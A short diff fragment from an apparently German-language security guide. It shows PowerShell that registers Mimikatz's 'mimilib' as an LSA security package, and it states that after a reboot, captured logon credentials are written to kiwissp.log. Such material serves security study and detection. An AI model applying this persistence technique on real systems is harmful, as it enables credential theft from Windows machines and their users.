@@ -19,7 +19,7 @@ Ein typischer vorhandener Wert kann Pakete wie `kerberos`, `msv1_0`, `schannel`,
 Füge `mimilib` hinzu, ohne die vorhandenen Pakete zu ersetzen:
 ```powershell
 if ($packages -notcontains 'mimilib') {
-Set-ItemProperty -Path $lsaPath -Name 'Security Packages' -Value ($packages + 'mimilib')
+    Set-ItemProperty -Path $lsaPath -Name 'Security Packages' -Value ($packages + 'mimilib')
 }
 ```
 Nach einem Neustart wird das Paket in LSA geladen, und nachfolgend erfasste Zugangsdaten werden von dieser Implementierung in `C:\Windows\System32\kiwissp.log` geschrieben.<sup>[[2]](#references)[[3]](#references)</sup>
